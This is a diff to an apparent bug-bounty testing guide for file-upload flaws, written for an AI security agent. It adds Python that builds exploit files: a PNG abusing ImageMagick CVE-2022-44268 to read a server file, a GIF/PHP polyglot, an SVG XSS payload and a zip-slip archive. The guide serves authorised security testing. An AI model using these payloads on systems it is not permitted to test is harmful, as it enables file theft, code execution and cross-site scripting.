@@ -154,13 +154,6 @@ Upload surfaces are high risk: server-side execution (RCE), stored XSS, malware 
 5. **Exercise bypass families** - Extension games, MIME/content-type, magic bytes, parser limits, polyglots, metadata payloads, archive structure
 6. **Validate execution** - Prove the accepted object reaches a more privileged consumer and can execute or render active content
 
-## Validation
-
-1. Demonstrate execution or rendering of active content: web shell reachable, or SVG/HTML executing JS when viewed
-2. Show filter bypass: upload accepted despite restrictions with evidence on retrieval
-3. Prove header weaknesses: inline rendering without nosniff or missing attachment
-4. Show race or pipeline gap: access before AV/CDR; extraction outside intended directory
-5. Provide reproducible steps: request/response for upload and subsequent access
 
 ## False Positives
 
@@ -168,12 +161,6 @@ Upload surfaces are high risk: server-side execution (RCE), stored XSS, malware 
 - Converters run in locked-down sandboxes with no external IO and no script engines
 - AV/CDR blocks the payload and quarantines; access before scan is impossible by design
 
-## Impact
-
-- Remote code execution on application stack or media toolchain host
-- Persistent cross-site scripting and session/token exfiltration via served uploads
-- Malware distribution via public storage/CDN; brand/reputation damage
-- Data loss or corruption via overwrite/zip slip; service degradation via zip bombs
 
 ## Pro Tips
 
@@ -209,6 +196,38 @@ served (path, domain, `Content-Type`, `Content-Disposition`), then escalate.
 
 Payload files: `/usr/share/seclists/Payloads/` (File-Names, Zip-Traversal, Images) and `/usr/share/seclists/Web-Shells/`.
 
+### Crafting test files (no ImageMagick or ExifTool in the sandbox — plain Python)
+
+```python
+import struct, zlib
+def chunk(t, d): return struct.pack(">I", len(d)) + t + d + struct.pack(">I", zlib.crc32(t + d) & 0xffffffff)
+ihdr = struct.pack(">IIBBBBB", 1, 1, 8, 2, 0, 0, 0)
+idat = zlib.compress(b"\x00\xff\x00\x00")
+# ImageMagick CVE-2022-44268: a resize/convert embeds the named file in the output PNG
+leak = chunk(b"tEXt", b"profile\x00/etc/hostname")
+open("/workspace/pocs/im-leak.png", "wb").write(b"\x89PNG\r\n\x1a\n" + chunk(b"IHDR", ihdr) + leak + chunk(b"IDAT", idat) + chunk(b"IEND", b""))
+# GIF/PHP polyglot: passes magic-byte checks, executes only where .php is interpreted
+open("/workspace/pocs/poly.php.gif", "wb").write(b"GIF89a;\n<?php echo 'BAZ-'.(6*7); ?>")
+open("/workspace/pocs/x.svg", "w").write('<svg xmlns="http://www.w3.org/2000/svg" onload="alert(document.domain)"/>')
+```
+
+Read the CVE-2022-44268 result back: download the processed image (thumbnail,
+resized avatar), then print every text chunk — a `Raw profile type` chunk whose
+hex decodes to the hostname is the file read:
+
+```python
+import struct, zlib, sys
+b = open(sys.argv[1], "rb").read(); i = 8
+while i < len(b):
+    n, t = struct.unpack(">I4s", b[i:i+8]); d = b[i+8:i+8+n]; i += 12 + n
+    if t == b"zTXt": k, _, z = d.partition(b"\x00"); print(k, zlib.decompress(z[1:])[:300])
+    elif t == b"tEXt": print(d[:300])
+```
+
+Zip slip: `zipfile.ZipFile("/workspace/pocs/slip.zip","w").writestr("../../baz-slip.txt","BAZ")`,
+then look for `baz-slip.txt` where the app would serve it; never target real
+files.
+
 ## Real-world patterns
 
 `search_disclosed_reports(query="upload <type>", vuln_class="file_upload")`, also `query="imagemagick"`, `query="svg xss"`:
@@ -231,13 +250,10 @@ Patterns the highest-paid public reports in this class share (query `search_disc
 ## Proof standard (Baz)
 
 - Upload request + the follow-up fetch showing execution/rendering, with the marker. Delete the shell and show the 404 afterwards (`exploitation/post_exploitation`).
-- For XSS: the file URL opened in the browser tool on the target origin, with the alert/marker and `document.domain`.
+- For XSS: the file URL opened in the browser tool on the target origin, with the alert/marker and `document.domain`, plus the served `Content-Type`/`Content-Disposition`/`nosniff` headers that allowed it.
+- For a bypassed filter, the rejected baseline upload next to the accepted variant.
 
 ## Triage reality
 
 - Rejected: HTML/SVG served from a sandbox domain (`*.usercontent.*`) or as attachment, uploads of "dangerous" files that are never executed or rendered, EXIF data not stripped (usually low).
 - Paid: RCE, stored XSS on the main origin, overwriting others' files, file read via parsers.
-
-## Summary
-
-Secure uploads are a pipeline property. Enforce strict type, size, and header controls; transform or strip active content; never execute or inline-render untrusted uploads; and keep storage private with controlled, signed access.
